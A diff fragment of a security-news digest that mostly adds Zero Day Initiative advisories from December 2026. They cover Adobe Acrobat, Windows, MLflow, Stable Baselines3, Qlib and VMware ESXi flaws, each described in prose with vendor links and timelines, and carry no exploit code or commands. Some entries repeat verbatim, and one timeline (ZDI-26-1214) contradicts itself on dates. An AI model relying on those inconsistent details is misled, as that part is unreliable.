+The specific flaw exists within the parsing of JPEG2000 files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1228: Adobe Acrobat Reader DC Font Parsing Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1228/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of embedded fonts. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1227: Adobe Acrobat Reader DC Font Parsing Out-Of-Bounds Read Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1227/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of embedded fonts. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this vulnerability to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1226: Adobe Acrobat Reader DC Font Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1226/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of embedded fonts. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1225: Adobe Acrobat Reader DC Font Parsing Use-After-Free Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1225/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of embedded fonts. The issue results from the lack of validating the existence of an object prior to performing operations on the object. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1224: Adobe Acrobat Reader DC Font Parsing Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1224/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of embedded fonts. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1223: Allegra importFile External XML Entity Processing Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1223/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Allegra
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Allegra. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the implementation of the importFile method. Due to the improper restriction of XML External Entity (XXE) references, a crafted document specifying a URI causes the XML parser to access the URI and embed the contents back into the XML document for further processing. An attacker can leverage this vulnerability to disclose information in the context of the service account.
+
+Additional Details
+
+Allegra has issued an update to correct this vulnerability. More details can be found at: https://alltena.com/en/resources/release-notes/release-notes-for-release-9-1-0/
+
+Disclosure Timeline
+
+2026-10-28 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
 
 ### [Microsoft Patches 1,300+ Flaws, Warns of Exchange Zero-Day](https://krebsonsecurity.com/2026/12/microsoft-patches-1300-flaws-warns-of-exchange-zero-day/)
 2026-12-09 · Krebs on Security
@@ -35821,6 +37137,368 @@ Microsoft’s December 2026 Security Updates
 
 Tenable plugins for Microsoft December 2026 Patch Tuesday Security Updates
 
+### [ZDI-26-1222: Microsoft Windows Remote Desktop Connection Client Uninitialized Memory Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1222/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Microsoft Windows
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Microsoft Windows. User interaction is required to exploit this vulnerability in that the target must connect to a malicious server.
+
+The specific flaw exists within the Remote Desktop Connection client. The issue results from the lack of proper initialization of memory prior to accessing it. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Microsoft has issued an update to correct this vulnerability. More details can be found at: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135317
+
+Disclosure Timeline
+
+2026-09-04 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+2026-12-08 - Advisory Updated
+
+Credit
+
+Kyeongmin Kim (@hareh4ru) of KAIST Hacking Lab
+
+### [ZDI-26-1221: Microsoft Windows EMF File Parsing NTLM Response Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1221/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Microsoft Windows
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Microsoft Windows. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of EMF image data. The issue results from incorrect implementation of a protection mechanism. An attacker can leverage this vulnerability to disclose NTLM responses in the context of the current user.
+
+Additional Details
+
+Microsoft has issued an update to correct this vulnerability. More details can be found at: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-121680
+
+Disclosure Timeline
+
+2026-08-04 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+2026-12-08 - Advisory Updated
+
+Credit
+
+Alex Williams from Pellera Technologies
+
+### [ZDI-26-1220: Microsoft Windows EMF File Parsing NTLM Response Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1220/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Microsoft Windows
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Microsoft Windows. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of EMF image data. The issue results from incorrect implementation of a protection mechanism. An attacker can leverage this vulnerability to disclose NTLM responses in the context of the current user.
+
+Additional Details
+
+Microsoft has issued an update to correct this vulnerability. More details can be found at: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-121680
+
+Disclosure Timeline
+
+2026-08-04 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+2026-12-08 - Advisory Updated
+
+Credit
+
+Alex Williams from Pellera Technologies
+
+### [ZDI-26-1219: Academy Software Foundation MaterialX CgltfLoader Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1219/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Academy Software Foundation MaterialX
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Academy Software Foundation MaterialX. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of GLTF data. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Academy Software Foundation has issued an update to correct this vulnerability. More details can be found at: https://github.com/AcademySoftwareFoundation/MaterialX/pull/2946/changes/84ed6997420cf1ac1bea3cb7a6b69911803173ad
+
+Disclosure Timeline
+
+2026-04-08 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+2026-12-08 - Advisory Updated
+
+Credit
+
+David Bors (@davidxbors), Catalin Iovita (@cataliniovita)
+
+### [ZDI-26-1218: (0Day) DLR-RM Stable Baselines3 BaseModel Deserialization of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1218/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of DLR-RM Stable Baselines3
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of DLR-RM Stable Baselines3. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the BaseModel.load method. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+06/18/26 - ZDI submitted the report to the vendor06/19/26 - the vendor acknowledged the receipt of the report10/19/26 - ZDI asked for updates11/04/26 - ZDI asked for updates11/04/26 - the vendor communicated that the reported behavior was not a vulnerability11/19/26 - ZDI provided additional technical evidence11/23/26 - ZDI notified the vendor of the intention to publish the case as a 0-day advisory
+
+-- Mitigation: Given the nature of the vulnerability, the only salient mitigation strategy is to restrict interaction with the product
+
+Disclosure Timeline
+
+2026-06-18 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+### [ZDI-26-1217: (0Day) DLR-RM Stable Baselines3 load_from_pkl Deserialization of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1217/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of DLR-RM Stable Baselines3
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of DLR-RM Stable Baselines3. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the load_from_pkl function. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+06/18/26 - ZDI submitted the report to the vendor06/19/26 - the vendor acknowledged the receipt of the report10/19/26 - ZDI asked for updates11/04/26 - ZDI asked for updates11/04/26 - the vendor communicated that the reported behavior was not a vulnerability11/19/26 - ZDI provided additional technical evidence11/23/26 - ZDI notified the vendor of the intention to publish the case as a 0-day advisory
+
+-- Mitigation: Given the nature of the vulnerability, the only salient mitigation strategy is to restrict interaction with the product
+
+Disclosure Timeline
+
+2026-06-18 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+### [ZDI-26-1216: (0Day) DLR-RM Stable Baselines3 VecNormalize Deserialization of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1216/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of DLR-RM Stable Baselines3
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of DLR-RM Stable Baselines3. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the VecNormalize.load method. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+06/18/26 - ZDI submitted the report to the vendor06/19/26 - the vendor acknowledged the receipt of the report10/19/26 - ZDI asked for updates11/04/26 - ZDI asked for updates11/04/26 - the vendor communicated that the reported behavior was not a vulnerability11/19/26 - ZDI provided additional technical evidence11/23/26 - ZDI notified the vendor of the intention to publish the case as a 0-day advisory
+
+-- Mitigation: Given the nature of the vulnerability, the only salient mitigation strategy is to restrict interaction with the product
+
+Disclosure Timeline
+
+2026-06-18 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+### [ZDI-26-1215: (0Day) DLR-RM Stable Baselines3 json_to_data Deserialization of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1215/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of DLR-RM Stable Baselines3
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of DLR-RM Stable Baselines3. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the json_to_data function. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+06/18/26 - ZDI submitted the report to the vendor06/19/26 - the vendor acknowledged the receipt of the report10/19/26 - ZDI asked for updates11/04/26 - ZDI asked for updates11/04/26 - the vendor communicated that the reported behavior was not a vulnerability11/19/26 - ZDI provided additional technical evidence11/23/26 - ZDI notified the vendor of the intention to publish the case as a 0-day advisory
+
+-- Mitigation: Given the nature of the vulnerability, the only salient mitigation strategy is to restrict interaction with the product
+
+Disclosure Timeline
+
+2026-06-18 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+### [ZDI-26-1214: (0Day) Microsoft Windows LNK File Handling NTLM Response Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1214/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Microsoft Windows
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Microsoft Windows. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of LNK files. The issue results from the failure to apply a protection mechanism. An attacker can leverage this vulnerability to disclose NTLM responses in the context of the current user.
+
+Additional Details
+
+09/03/26 - ZDI reported the vulnerability to the vendor06/24/26 - the vendor acknowledged the receipt of the report11/16/26 - the vendor communicated that the issue did not meet the bar for immediate servicing11/20/26 - ZDI notified the vendor of the intention to publish the case as a 0-day advisory
+
+-- Mitigation: Given the nature of the vulnerability, the only salient mitigation strategy is to restrict interaction with the product
+
+Disclosure Timeline
+
+2026-09-03 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+2026-12-08 - Advisory Updated
+
+Credit
+
+Len Sadowski (lytnc) and Oğuz Bektaş (_ozb_)
+
+### [ZDI-26-1213: (0Day) Microsoft Qlib Deserialization of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1213/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Microsoft Qlib
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Microsoft Qlib. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the Serializable class. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+07/17/26 - ZDI reported the vulnerability to the vendor07/22/26 - the vendor acknowledged the receipt of the report07/24/26 - the vendor communicated that the issue did not meet the bar for immediate servicing11/20/26 - ZDI notified the vendor of the intention to publish the case as a 0-day advisory
+
+-- Mitigation: Given the nature of the vulnerability, the only salient mitigation strategy is to restrict interaction with the product
+
+Disclosure Timeline
+
+2026-07-17 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+### [ZDI-26-1212: (0Day) Microsoft Qlib qrun Template Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1212/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Microsoft Qlib
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Microsoft Qlib. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the qrun command-line interface. The issue results from the lack of proper validation of a user-supplied string before processing it with the template engine. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+07/17/26 - ZDI reported the vulnerability to the vendor07/17/26 - the vendor communicated that the reported issue was not a security vulnerability10/29/26 - ZDI disagreed with the vendor’s assessment and provided more evidence11/20/26 - ZDI notified the vendor of the intention to publish the case as a 0-day advisory
+
+-- Mitigation: Given the nature of the vulnerability, the only salient mitigation strategy is to restrict interaction with the product
+
+Disclosure Timeline
+
+2026-07-17 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+### [ZDI-26-1211: (0Day) Microsoft Qlib Expression Parser Code Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1211/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Microsoft Qlib
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Microsoft Qlib. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of data expressions. The issue results from the lack of proper validation of a user-supplied string before using it to execute Python code. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+07/17/26 – ZDI reported the vulnerability to the vendor07/17/26 – the vendor communicated that the reported issue was not a security vulnerability10/29/26 – ZDI disagreed with the vendor’s assessment and provided more evidence11/20/26 – ZDI notified the vendor of the intention to publish the case as a 0-day advisory
+
+-- Mitigation: Given the nature of the vulnerability, the only salient mitigation strategy is to restrict interaction with the product
+
+Disclosure Timeline
+
+2026-07-17 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+### [ZDI-26-1210: (0Day) Microsoft WinDbg Untrusted Pointer Dereference Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1210/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute high-privileged code on a kernel debugging target machine in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to execute arbitrary code on affected installations of Microsoft WinDbg. An attacker must first obtain the ability to execute high-privileged code on a kernel debugging target machine in order to exploit this vulnerability.
+
+The specific flaw exists within the debugging engine. The issue results from the lack of proper validation of a user-supplied value prior to dereferencing it as a pointer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+06/24/26 – ZDI reported the vulnerability to the vendor06/24/26 – the vendor acknowledged the receipt of the report10/13/26 – the vendor communicated that the issue did not meet the bar for immediate servicing11/20/26 – ZDI notified the vendor of the intention to publish the case as a 0-day advisory
+
+-- Mitigation: Given the nature of the vulnerability, the only salient mitigation strategy is to restrict interaction with the product
+
+Disclosure Timeline
+
+2026-06-23 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+### [ZDI-26-1209: VMware ESXi Binding Record Stack-based Buffer Overflow Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1209/)
+2026-12-08 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of VMware ESXi. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the parsing of binding records. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a fixed-length stack-based buffer. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of the kernel.
+
+Additional Details
+
+VMware has issued an update to correct this vulnerability. More details can be found at: https://support.broadcom.com/web/ecx/support-content-notification/-/external/content/SecurityAdvisories/0/39626
+
+Disclosure Timeline
+
+2026-07-07 - Vulnerability reported to vendor
+
+2026-12-08 - Coordinated public release of advisory
+
+2026-12-08 - Advisory Updated
+
+Credit
+
+Gwangun Jung (@pr0ln) of Theori, with Xint Code
+
 ### [CISA Adds Critical Azure API Flaw to KEV Catalog](https://www.darkreading.com/vulnerabilities-threats/cisa-adds-critical-azure-api-flaw-kev-catalog)
 2026-12-07 · Dark Reading
 Evidence: press · 2 sources · no text
@@ -36090,6 +37768,704 @@ Image credits: Stockinq / Shutterstock.com
 ### [CVE-2026-15409, CVE-2026-15410 Hit SonicWall SMA1000](https://news.google.com/rss/articles/CBMid0FVX3lxTE5xMVZpcmRhRndDQ1NseUQyNnZBQTVRdGYwVUotb29QbzRzR1RuN2RleGE5WWlYalRXM0FPTEtBTVVNVUl6TlBJMUFWMWV2Y0Y4RzNsTjBSQmY2MnhjUWU5Q09rbURXXzJlWlRtdHZzbjVDWVc3dmZV0gF8QVVfeXFMTnpxT1FkeWpPT0x5SjZiOHozMEppRERzSTdXS3ZRcmJGOVpFdWhoUnVuOURKaVZLcW1TbmFONHBZcFFHUjdtM2pOWUpLQWY3em5UWnpwMGdjczVQQnRYU3FsZXhwUHRGRkNpZkthcEZsa0VyWUtMRi1Ob0JTNQ?oc=5)
 2026-12-07 · Google News: SonicWall · SonicWall
 Evidence: aggregator · aggregator only · no text
+
+### [ZDI-26-1208: MLflow PyTorch pickle_module_info Code Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1208/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow. User interaction is required to exploit this vulnerability in that the target must open a malicious file.
+
+The specific flaw exists within the loading of PyTorch models. The issue results from the lack of proper validation of a user-supplied string before using it to execute Python code. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+https://github.com/mlflow/mlflow/pull/26863Mitigation text:
+
+Loading an MLflow model can run code supplied by the model. Only load models from sources you trust.To refuse models that run their own code, upgrade to MLflow 3.18.0 or later and set MLFLOWALLOWMODELCODEEXECUTION=false in every process that loads models you do not fully trust.With this setting MLflow refuses pickle and cloudpickle models, models logged with a code directory (codepaths), Models From Code, models stored in a directory on the Python path, and all models loaded through mlflow.pyfunc.loadmodel.MLFLOWALLOWPICKLE_DESERIALIZATION=false refuses only pickle models and does not cover this issue.Details:https://mlflow.org/docs/latest/ml/tracking/pickle-free-models/#global-configuration-to-refuse-model-code-execution
+
+Disclosure Timeline
+
+2026-03-30 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1207: MLflow XGBoost model_class Code Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1207/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow. User interaction is required to exploit this vulnerability in that the target must open a malicious file.
+
+The specific flaw exists within the loading of XGBoost models. The issue results from the lack of proper validation of a user-supplied string before using it to execute Python code. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+https://github.com/mlflow/mlflow/pull/27000Mitigation text:
+
+Loading an MLflow model can run code supplied by the model. Only load models from sources you trust.To refuse models that run their own code, upgrade to MLflow 3.18.0 or later and set MLFLOWALLOWMODELCODEEXECUTION=false in every process that loads models you do not fully trust.With this setting MLflow refuses pickle and cloudpickle models, models logged with a code directory (codepaths), Models From Code, models stored in a directory on the Python path, and all models loaded through mlflow.pyfunc.loadmodel.MLFLOWALLOWPICKLE_DESERIALIZATION=false refuses only pickle models and does not cover this issue.Details: https://mlflow.org/docs/latest/ml/tracking/pickle-free-models/#global-configuration-to-refuse-model-code-execution
+
+Disclosure Timeline
+
+2026-03-30 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1206: MLflow TensorFlow keras_module Code Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1206/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow. User interaction is required to exploit this vulnerability in that the target must open a malicious file.
+
+The specific flaw exists within the loading of TensorFlow models. The issue results from the lack of proper validation of a user-supplied string before using it to execute Python code. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+https://github.com/mlflow/mlflow/pull/27000Mitigation text:
+
+Loading an MLflow model can run code supplied by the model. Only load models from sources you trust.To refuse models that run their own code, upgrade to MLflow 3.18.0 or later and set MLFLOWALLOWMODELCODEEXECUTION=false in every process that loads models you do not fully trust.With this setting MLflow refuses pickle and cloudpickle models, models logged with a code directory (codepaths), Models From Code, models stored in a directory on the Python path, and all models loaded through mlflow.pyfunc.loadmodel.MLFLOWALLOWPICKLE_DESERIALIZATION=false refuses only pickle models and does not cover this issue.Details: https://mlflow.org/docs/latest/ml/tracking/pickle-free-models/#global-configuration-to-refuse-model-code-execution
+
+Disclosure Timeline
+
+2026-03-30 - Vulnerability reported to vendor
+
+2026-12-07 - Coordinated public release of advisory
+
+2026-12-07 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1205: MLflow TensorFlow keras_module Code Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1205/)
+2026-12-07 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of MLflow. User interaction is required to exploit this vulnerability in that the target must open a malicious file.
+
+The specific flaw exists within the loading of TensorFlow models. The issue results from the lack of proper validation of a user-supplied string before using it to execute Python code. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+https://github.com/mlflow/mlflow/pull/27000Mitigation text:
+
